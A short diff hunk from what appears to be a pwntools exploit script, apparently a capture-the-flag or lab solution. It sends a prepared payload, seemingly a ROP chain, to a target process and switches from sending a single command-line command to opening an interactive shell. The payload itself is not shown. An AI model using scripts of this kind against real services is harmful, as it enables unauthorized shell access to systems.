@@ -62,7 +62,4 @@ payload += chain
 print(hexdump(payload))
 
 p.sendline(payload)
-print(p.recvall(timeout=0.5))
-p.sendline(args.CMD.encode())
-print(p.recvall(timeout=0.5))
-pp.interactive()
+p.interactive()
